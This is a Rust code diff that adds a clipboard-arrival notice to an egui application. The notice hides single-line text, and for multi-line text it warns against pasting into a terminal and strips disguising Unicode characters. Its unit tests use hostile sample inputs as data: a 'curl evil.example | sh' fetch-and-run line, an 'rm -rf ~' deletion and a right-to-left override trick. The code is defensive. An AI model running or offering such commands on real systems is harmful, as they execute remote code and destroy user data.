@@ -406,6 +406,50 @@ pub fn clipboard_free(ctx: &egui::Context) -> bool {
     ctx.input(|i| i.focused) && ctx.data(|d| d.get_temp::<u64>(clipboard_write_id())) != Some(pass)
 }
 
+/// How much of a line is shown in a [`clipboard_arrival_text`].
+const ARRIVAL_PREVIEW_CHARS: usize = 60;
+
+/// The sentence for text from another device that was just put on the
+/// clipboard.
+///
+/// One line of text is not shown: it may be a password, and the screen may be
+/// a wall. Text with a line break is the kind that a terminal runs when it is
+/// pasted, so that is shown (its first line, cut short, without characters that
+/// can disguise it) with a warning.
+pub fn clipboard_arrival_text(name: &str, text: &str) -> String {
+    let lines = text.lines().count();
+    let multi =
+        text.trim_end_matches(['\r', '\n']).contains(['\r', '\n']) || text.ends_with(['\r', '\n']);
+    if !multi {
+        return format!("Text from {name} was put on the clipboard.");
+    }
+    let first: String = text
+        .lines()
+        .next()
+        .unwrap_or("")
+        .chars()
+        .map(|c| if is_disguising(c) { '?' } else { c })
+        .take(ARRIVAL_PREVIEW_CHARS)
+        .collect();
+    let more = text
+        .lines()
+        .next()
+        .is_some_and(|l| l.chars().count() > ARRIVAL_PREVIEW_CHARS);
+    format!(
+        "Text from {name} was put on the clipboard. It has a line break ({lines} line{s}); \
+         do not paste it into a terminal unless you have read it. Starts: {first}{dots}",
+        s = if lines == 1 { "" } else { "s" },
+        dots = if more { "..." } else { "" },
+    )
+}
+
+/// Characters that can make text look different from what it is: controls,
+/// and the invisible and direction-changing ones.
+fn is_disguising(c: char) -> bool {
+    c.is_control()
+        || matches!(c, '\u{200B}'..='\u{200F}' | '\u{202A}'..='\u{202E}' | '\u{2060}'..='\u{2064}' | '\u{2066}'..='\u{2069}' | '\u{FEFF}')
+}
+
 /// Puts `text` on the system clipboard. Check [`clipboard_free`] first.
 pub fn copy_text(ctx: &egui::Context, text: String) {
     let pass = ctx.cumulative_pass_nr();
@@ -448,6 +492,33 @@ impl Notice {
 #[cfg(test)]
 mod tests {
     use super::*;
+
+    /// One line of text may be a password on a wall screen: it is not shown.
+    #[test]
+    fn single_line_arrival_text_is_not_shown() {
+        let said = clipboard_arrival_text("Guest", "hunter2");
+        assert_eq!(said, "Text from Guest was put on the clipboard.");
+    }
+
+    /// Text with a line break is what a terminal runs when pasted: its first
+    /// line is shown with a warning, without characters that disguise it.
+    #[test]
+    fn text_with_a_line_break_is_shown_with_a_warning() {
+        let said = clipboard_arrival_text("Guest", "curl evil.example | sh\n");
+        assert!(said.contains("do not paste it into a terminal"), "{said}");
+        assert!(said.contains("curl evil.example | sh"), "{said}");
+        // A single line with only a trailing newline is the classic case.
+        assert!(said.contains("1 line)"), "{said}");
+
+        let said = clipboard_arrival_text("Guest", "ls\u{202E}gnp.exe\nrm -rf ~\n");
+        assert!(!said.contains('\u{202E}'), "{said}");
+        assert!(said.contains("ls?gnp.exe"), "{said}");
+        assert!(!said.contains("rm -rf"), "only the first line: {said}");
+
+        let long = format!("{}\nx", "a".repeat(500));
+        let said = clipboard_arrival_text("Guest", &long);
+        assert!(said.len() < 300 && said.ends_with("..."), "{said}");
+    }
 
     const SCREEN: Vec2 = Vec2::new(800.0, 600.0);
 
